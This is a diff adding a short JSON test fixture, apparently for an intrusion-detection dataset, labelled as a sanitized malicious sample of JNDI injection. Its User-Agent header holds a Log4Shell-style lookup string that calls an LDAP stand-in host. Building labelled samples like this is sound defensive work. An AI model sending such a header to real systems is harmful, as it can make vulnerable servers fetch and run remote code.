@@ -1,0 +1,18 @@
+{
+  "id": "jndi-marker-001",
+  "category": "jndi_injection",
+  "protocol_hint": "http",
+  "description": "Sanitized JNDI-style marker using a non-routable example domain.",
+  "payload": {
+    "method": "GET",
+    "path": "/",
+    "headers": {
+      "User-Agent": "${jndi:ldap://example.invalid/a}"
+    }
+  },
+  "labels": {
+    "malicious": true,
+    "family": "jndi_injection",
+    "sanitized": true
+  }
+}
